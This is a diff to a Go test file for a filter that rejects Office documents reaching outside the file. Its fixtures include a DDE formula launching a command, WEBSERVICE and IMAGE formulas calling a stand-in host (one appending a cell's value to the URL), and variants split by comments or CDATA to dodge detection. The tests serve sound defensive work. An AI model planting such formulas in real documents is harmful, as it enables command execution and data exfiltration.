@@ -69,6 +69,8 @@ func TestAnOfficeDocumentIsParsedNotSearched(t *testing.T) {
 		"hyperlink field":     {doc(`<w:fldSimple w:instr="HYPERLINK \l &quot;link&quot;"/>`), true},
 		"power query":         {map[string]string{"customXml/item1.xml": `<DataMashup xmlns="http://schemas.microsoft.com/DataMashup">AAA</DataMashup>`}, false},
 		"dde link":            {map[string]string{"word/x.xml": `<ddeLink ddeService="cmd"/>`}, false},
+		"database field":      {doc(`<w:fldSimple w:instr="DATABASE \d &quot;c:\\x.mdb&quot;"/>`), false},
+		"math fraction":       {doc(`<m:oMath xmlns:m="http://schemas.openxmlformats.org/officeDocument/2006/math"><m:f><m:num><m:r><m:t>a|b</m:t></m:r></m:num></m:f></m:oMath>`), true},
 		"encrypted or oddity": {map[string]string{"word/../x.xml": "<a/>"}, false},
 	} {
 		ext, why := officeKind(docx(t, c.extra))
@@ -94,13 +96,21 @@ func TestAWorkbookThatReachesOutIsNotKept(t *testing.T) {
 		extra map[string]string
 		kept  bool
 	}{
-		"sum":            {sheet("SUM(A1:A3)"), true},
-		"dde":            {sheet(`cmd|' /c calc'!A0`), false},
-		"web service":    {sheet(`WEBSERVICE("http://x.example")`), false},
-		"external":       {map[string]string{"xl/externalLinks/externalLink1.xml": "<externalLink/>"}, false},
-		"connection":     {map[string]string{"xl/connections.xml": "<connections/>"}, false},
-		"macro sheet":    {map[string]string{"xl/macrosheets/sheet1.xml": "<a/>"}, false},
-		"two main parts": {map[string]string{"word/document.xml": "<a/>"}, false},
+		"sum":                {sheet("SUM(A1:A3)"), true},
+		"dde":                {sheet(`cmd|' /c calc'!A0`), false},
+		"web service":        {sheet(`WEBSERVICE("http://x.example")`), false},
+		"external":           {map[string]string{"xl/externalLinks/externalLink1.xml": "<externalLink/>"}, false},
+		"connection":         {map[string]string{"xl/connections.xml": "<connections/>"}, false},
+		"macro sheet":        {map[string]string{"xl/macrosheets/sheet1.xml": "<a/>"}, false},
+		"split by a comment": {sheet(`WEBSER<!--x-->VICE("http://x.example/"&amp;A1)`), false},
+		"split by cdata":     {sheet(`cmd<![CDATA[|]]>' /c calc'!A0`), false},
+		"image":              {sheet(`IMAGE("http://x.example/a.png")`), false},
+		"sheet elsewhere":    {map[string]string{"data/s1.xml": `<worksheet><sheetData><row><c><f>WEBSERVICE("http://x")</f></c></row></sheetData></worksheet>`}, false},
+		"defined name":       {map[string]string{"xl/workbook.xml": `<workbook><definedNames><definedName name="x">WEBSERVICE("http://x")</definedName></definedNames></workbook>`}, false},
+		"conditional format": {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><conditionalFormatting><cfRule><formula>WEBSERVICE("http://x")</formula></cfRule></conditionalFormatting></worksheet>`}, false},
+		"validation":         {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><dataValidations><dataValidation><formula1>WEBSERVICE("http://x")</formula1></dataValidation></dataValidations></worksheet>`}, false},
+		"web add-in":         {map[string]string{"xl/_rels/workbook.xml.rels": `<Relationships><Relationship Id="r1" Type="http://schemas.microsoft.com/office/2011/relationships/webextension" Target="webextensions/webextension1.xml"/></Relationships>`}, false},
+		"two main parts":     {map[string]string{"word/document.xml": "<a/>"}, false},
 	} {
 		ext, why := officeKind(book(c.extra))
 		if (ext == ".xlsx") != c.kept || (why == "") != c.kept {
